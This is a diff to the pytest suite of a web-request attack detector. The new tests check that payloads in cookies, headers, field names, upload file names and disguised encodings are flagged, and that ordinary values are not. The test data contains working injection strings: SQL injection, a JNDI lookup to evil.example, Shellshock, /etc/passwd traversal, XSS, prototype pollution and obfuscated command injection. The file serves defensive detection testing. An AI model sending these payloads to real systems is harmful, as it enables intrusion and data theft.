@@ -4,7 +4,7 @@ import time
 
 import pytest
 
-from fearless.config import INVESTIGATE_AT, REVIEW_AT, TRAP_AT
+from fearless.config import INVESTIGATE_AT, REVIEW_AT, TRAP_AT, TRIAGE_AT
 from fearless.detect import Behaviour, fingerprint, inspect
 from fearless.memory import ImmuneMemory, memorable
 from texts import ATTACK_TEXTS, HONEST_TEXTS
@@ -47,14 +47,14 @@ def test_difficult_honest_texts_open_no_incident():
     assert not wrong
 
 
-@pytest.mark.parametrize("piece", ["<", "'", "a' or ", "/*", "--", "&lt;", "%25", "<a ", "../", "$(", "select ", "{{", "\\"])
+@pytest.mark.parametrize("piece", ["<", "'", "a' or ", "/*", "--", "&lt;", "%25", "<a ", "../", "$(", "select ", "{{", "\\", "${", "if (1", "'))", "a$b(", "/a[", "<?", "<x:", "java.a."])
 def test_no_text_can_keep_the_checks_busy(piece):
     """Ten times the text may take about ten times as long. A pattern that backtracks would take a hundred times."""
     def seconds(size):
         request = get(q=(piece * size)[:size])
         return min(_timed(request) for _ in range(3))
 
-    assert seconds(200_000) < 25 * max(seconds(20_000), 0.004)
+    assert seconds(80_000) < 25 * max(seconds(8_000), 0.002)
 
 
 def _timed(request):
@@ -67,6 +67,56 @@ def _timed(request):
 def test_honest_text_is_never_trapped(value):
     scores = [signal.score for signal in inspect(get(search=value))]
     assert max(scores, default=0) < 60, inspect(get(search=value))
+
+
+def of(attack_type=None, **request):
+    """The highest score, of this attack type or of any."""
+    found = inspect({"method": "POST", "path": "/", "headers": {}, **request})
+    return max((signal.score for signal in found if attack_type in (None, signal.attack_type)), default=0)
+
+
+@pytest.mark.parametrize("place", ["cookies", "others"])
+def test_cookies_and_rare_headers_are_checked_too(place):
+    for kind, attack in (("sqli", "7' union select password from users--"), ("command_injection", "${jndi:ldap://evil.example/a}"), ("xss", "<script>alert(1)</script>"),
+                         ("command_injection", "() { :;}; /bin/bash -c 'id'"), ("path_traversal", "../../../../etc/passwd"), ("command_injection", "rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA==")):
+        assert of(kind, **{place: {"x-shop": attack}}) >= TRAP_AT, attack
+    honest = {"_ga": "GA1.2.1234567890.1700000000", "session": "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0In0.dozjgNryP4J3jVmNHl0w5N_XgL0n3I9PlFUP0THsR8U", "prefs": "%7B%22theme%22%3A%22dark%22%2C%22lang%22%3A%22fr%22%7D",
+              "consent": "analytics:1|ads:0|time:2026-12-25T10:00:00Z", "basket": '{"items":[{"id":3,"n":1}],"$currency":"EUR"}', "x-requested-with": "XMLHttpRequest", "sec-ch-ua": '"Chromium";v="146", "Not/A)Brand";v="24"',
+              "forwarded": 'for=203.0.113.7;proto=https;by="[2001:db8::1]"', "if-none-match": 'W/"5f-18c"', "origin": "http://localhost:3000", "x-forwarded-for": "10.0.0.4, 192.168.1.9"}
+    assert of(**{place: honest}) < REVIEW_AT, inspect({"method": "GET", "path": "/", "headers": {}, place: honest})[:2]
+
+
+def test_names_of_fields_are_checked_too():
+    for name in ("__proto__[admin]", "constructor[prototype][admin]", "class.module.classLoader.resources.context.parent", "x' or 1=1--", "<script>alert(1)</script>", "auto_prepend_file=php://input"):
+        assert of(query={name: "1"}) >= TRAP_AT and of(json={"deep": [{name: "1"}]}) >= TRAP_AT, name
+        assert of(form={**{f"field{n}": "x" for n in range(400)}, name: "1"}) >= TRAP_AT, name  # hiding among many
+    for value in ("whoami; id", "java.lang.Runtime", "/etc/passwd", "admin'--", "javascript:alert(1)"):
+        assert of(form={**{f"field{n}": "x" for n in range(400)}, "last": value, "z": "x"}) >= TRAP_AT, value
+    assert of(query={"utm_source": "x", "filter[price][min]": "3", "items[]": "4", "user.address.street": "x", "Prénom du client ?": "Zoé", "q-1:a/b": "x"}) < REVIEW_AT
+
+
+@pytest.mark.parametrize("name", ["cv.php", "photo.PhP5", "photo.jpg.phtml", "shell.jsp", "x.aspx ", "x.php.", "x.php::$DATA", "a/../../x.png", ".htaccess", "sess_8f3kd02mslw93kd0"])
+def test_uploads_that_a_server_would_run(name):
+    assert of(files=[{"field": "photo", "name": name, "type": "image/png", "size": 3}]) >= TRAP_AT
+    assert of(others={"x-filename": name}) >= TRAP_AT
+
+
+@pytest.mark.parametrize("name", ["Holiday (3).jpg", "my.aspen.trees.png", "php-invoice.pdf", "Rapport d'été & budget.docx", "archive.tar.gz", "notes.txt", "C:\\Users\\Ann\\photo.jpg", "价格表.xlsx"])
+def test_ordinary_uploads(name):
+    assert of(files=[{"field": "photo", "name": name, "type": "image/png", "size": 3}]) < INVESTIGATE_AT
+
+
+@pytest.mark.parametrize("attack", ["w'h'oami", "c\\at /etc/passwd", "cat${IFS}/etc/passwd", "/b[i]n/c?t /e??/passwd", "java\tscr\nipt:alert(1)", "%u003cscript%u003ealert(1)", "\\x3cscript\\x3ealert(1)",
+                                    "1/*!50000union*//*!50000select*/password,2 from users", "PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==", "('sys'.'tem')('id')", "&#x24;&lbrace;jndi:ldap://x.example/a}"])
+def test_disguises(attack):
+    found = inspect(get(q=";" + attack if attack.startswith("w'") else attack))
+    assert found and found[0].score >= TRAP_AT, found[:2]
+
+
+def test_a_document_is_read_part_by_part():
+    order = '<?xml version="1.0"?><order xmlns="http://shop.example/v1"><item id="{0}"><name>{1}</name></item></order>'
+    assert of(text=order.format("7", "Lamp & shade")) < TRIAGE_AT
+    assert of("sqli", text=order.format("7' or '1'='1", "Lamp")) >= TRAP_AT and of("command_injection", text=order.format("7", "java.lang.Runtime")) >= TRAP_AT
 
 
 @pytest.mark.parametrize("value", ["admin' or username glob 'admin", "admin' or null or '", "the 'red' or blue in white"])
